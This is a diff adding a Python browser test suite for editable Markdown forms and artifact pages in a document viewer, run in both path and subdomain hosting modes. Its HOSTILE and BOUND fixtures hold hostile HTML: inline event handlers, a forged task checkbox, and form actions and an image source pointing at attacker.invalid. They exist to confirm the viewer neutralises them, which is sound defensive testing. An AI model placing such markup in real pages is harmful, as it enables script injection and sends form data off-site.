@@ -1,0 +1,181 @@
+"""Editable artifacts over real Chromium + the owned server, PostgreSQL and filesystem.
+
+Behavioral-Active / Effectual / Good Communication: the form of a Markdown document in the viewer and the script for
+an artifact's own pages are driven as a reader drives them, in both hosting modes, and what they stored is read
+back through the management API.
+"""
+import json
+import os
+from pathlib import Path
+import subprocess
+import sys
+import unittest
+
+sys.path.insert(0, str(Path(__file__).resolve().parent))
+import browser_fixtures as bf
+
+FORM = """# Rebuild decisions
+
+## When
+
+<label><input type="radio" name="window" value="tonight"> Tonight</label>
+<label><input type="radio" name="window" value="weekend" checked> Saturday morning</label>
+
+## Scope
+
+- [x] Rebuild the lexical index
+- [ ] Rebuild the embedding index
+
+Shards per node: <select name="shards"><option>2</option><option selected>4</option><option>8</option></select>
+
+Areas: <label><input type="checkbox" name="areas" value="search"> Search</label> <label><input type="checkbox" name="areas" value="viewer" checked> Viewer</label>
+
+## Notes
+
+Reviewer: <input type="text" name="reviewer" placeholder="your name">
+
+Title: <input type="text" name="title">
+
+<textarea name="notes" rows="3" placeholder="Anything the agent should know"></textarea>
+
+<button name="decision" value="approve">Approve</button>
+<button name="decision" value="reject">Send back</button>
+""".encode()
+
+PLAIN = b"""# Plain
+
+- [x] done
+- [ ] pending
+
+<textarea name="notes"></textarea>
+
+<input type="text" name="x" value="untrusted">
+"""
+
+HOSTILE = b"""# Hostile
+
+- [x] A genuine task
+
+<span data-manure-task="7" role="img" aria-label="Completed task">\xe2\x98\x91</span> forged
+
+<input type="file" name="upload"> <input type="password" name="secret"> <input type="hidden" name="hidden" value="h"> <input type="image" name="img" src="https://attacker.invalid/x.png" alt="x"> <input type="number" name="n">
+
+Handler: <input type="text" name="handler" onchange="window.__viewerExecuted=true" oninput="window.__viewerExecuted=true" onfocus="window.__viewerExecuted=true" autofocus>
+
+Twice: <input type="text" name="reviewer"> <input type="text" name="reviewer">
+
+<form action="https://attacker.invalid/submit" method="post"><input type="text" name="inform"> <button name="go" value="1">Go</button></form>
+
+<button name="decision" value="x" formaction="https://attacker.invalid/act">Decide</button>
+"""
+
+INDEX = """<!doctype html><meta charset="utf-8"><title>Board</title>
+<h1>Board</h1><pre id="out"></pre><p id="error"></p><button id="go">Add</button>
+<script type="module">
+  import { load, save, ValuesError } from './__manure/editable.js';
+  const show = state => {
+    document.querySelector('#out').textContent = JSON.stringify(state.values);
+    document.body.dataset.revision = String(state.revision);
+    document.body.dataset.editable = String(state.editable);
+  };
+  let state = await load();
+  show(state);
+  document.querySelector('#go').addEventListener('click', async () => {
+    try {
+      state = await save({ counter: (state.values.counter ?? 0) + 1, board: { columns: ['todo', 'done'], 'é𐐀': null } });
+      show(state);
+    } catch (error) { document.querySelector('#error').textContent = error instanceof ValuesError ? error.code : 'defect: ' + error; }
+  });
+  document.body.dataset.ready = '1';
+</script>
+""".encode()
+
+NESTED = b"""<!doctype html><meta charset="utf-8"><title>Nested</title><pre id="out"></pre>
+<script type="module">
+  import { load } from '../__manure/editable.js';
+  document.querySelector('#out').textContent = JSON.stringify((await load()).values);
+  document.body.dataset.ready = '1';
+</script>
+"""
+
+BOUND = b"""<!doctype html><meta charset="utf-8"><title>Bound</title>
+<body data-manure-bind>
+<form action="https://attacker.invalid/submit"><input type="text" name="reviewer"></form>
+<label><input type="checkbox" name="approved"> Approved</label>
+<label><input type="radio" name="size" value="s"> S</label> <label><input type="radio" name="size" value="m" checked> M</label>
+<select name="colour"><option>red</option><option selected>blue</option></select>
+<input type="number" name="count" value="3">
+<button id="save" data-manure-save>Save</button> <span id="status" data-manure-status></span>
+<button name="decision" value="ship">Ship</button>
+<script type="module" src="__manure/editable.js"></script>
+</body>
+"""
+
+
+class EditableBrowserTests(unittest.TestCase):
+    def run_editable(self, mode):
+        viewer_dir = Path(os.environ.get("MANURE_TEST_VIEWER_DIR", str(
+            Path(__file__).resolve().parents[1] / "web/viewer/dist"))).resolve()
+        self.assertTrue((viewer_dir / "editable.js").is_file(),
+                        f"Viewer bundle missing: {viewer_dir / 'editable.js'}; build viewer assets first")
+        fix = bf.start_server(suffix_mode=mode, config_overrides={
+            "viewer_dir": str(viewer_dir), "rate_limit_per_min": 10000, "login_rate_per_min_per_ip": 1000})
+        self.addCleanup(fix.close)
+        auth = {"Authorization": f"Bearer {fix.identity.token}"}
+        records = {}
+
+        def current(command):
+            answer = fix.http.current(fix.api_base, command, headers=auth)
+            self.assertEqual(answer.status, 200, answer.json())
+            return answer.current_result
+
+        def upload(key, files, *, visibility="public", kind="file", editable=True):
+            record = bf.upload_fixture(fix, name="editable-" + key, kind=kind, visibility=visibility, files=files)
+            record["content_url"] = bf.content_url_for(fix, record["artifact_id"])
+            if editable:
+                self.assertTrue(current(bf.cp.Command_SetEditable(record["artifact_id"], True)).values.editable)
+            records[key] = record
+
+        upload("form", {"form.md": FORM})
+        upload("plain", {"plain.md": PLAIN}, editable=False)
+        upload("hostile", {"hostile.md": HOSTILE})
+        upload("closed", {"form.md": FORM})
+        earlier = bf.cp.ValueChange([bf.cp.ValueEntry("window", '"tonight"'), bf.cp.ValueEntry("task-2", "true"),
+                                     bf.cp.ValueEntry("reviewer", '"an earlier reader"')], [])
+        current(bf.cp.Command_PutValues(records["closed"]["artifact_id"], earlier))
+        current(bf.cp.Command_SetEditable(records["closed"]["artifact_id"], False))
+        upload("closing", {"form.md": FORM})
+        upload("external", {"form.md": FORM}, visibility="external")
+        upload("listing", {"README.md": FORM, "data.txt": b"beside the form\n"}, kind="dir")
+        upload("page", {"index.html": INDEX, "sub/page.html": NESTED, "bound.html": BOUND}, kind="dir")
+        payload = {"base": fix.api_base, "token": fix.identity.token, "core": bf.playwright_core_path(), "browser": bf.chromium_bin(),
+                   "mode": mode, "resolver": bf.HOST_RESOLVER_RULES, "records": records}
+        result = subprocess.run([bf.node_bin(), str(Path(__file__).resolve().parent / "browser/editable.mjs")],
+                                input=json.dumps(payload).encode(), capture_output=True, timeout=240)
+        output = (result.stdout + result.stderr).decode("utf-8", "replace")
+        for secret in [fix.identity.token] + [record["external_password"] for record in records.values() if record.get("external_password")]:
+            output = output.replace(secret, "[REDACTED]")
+        self.assertEqual(result.returncode, 0, output[-12000:])
+        report = json.loads(result.stdout)
+        self.assertEqual(len(report), 12, report)
+        self.assertTrue(all(item["ok"] for item in report), report)
+        for item in report:
+            print("ok - " + mode + " editable: " + item["name"])
+        # What the readers left, as the agent reads it: every edit of an anonymous reader has no author, the one made
+        # through the management API has its user, and the history holds every edit in order.
+        history = current(bf.cp.Command_ListEdits(records["form"]["artifact_id"], None, 50)).page
+        self.assertEqual([edit.revision for edit in history.edits], [5, 4, 3, 2, 1])
+        self.assertEqual({edit.author for edit in history.edits}, {None})
+        self.assertEqual([entry.key for entry in history.edits[-1].change.set], ["window", "task-2", "shards", "areas", "title", "notes"])
+        closed = current(bf.cp.Command_ListEdits(records["closed"]["artifact_id"], None, 50)).page
+        self.assertEqual([(edit.revision, edit.author) for edit in closed.edits], [(1, fix.identity.user_id)])
+
+    def test_path_editable_forms_and_pages(self):
+        self.run_editable("path")
+
+    def test_subdomain_editable_forms_and_pages(self):
+        self.run_editable("separate")
+
+
+if __name__ == "__main__":
+    unittest.main()
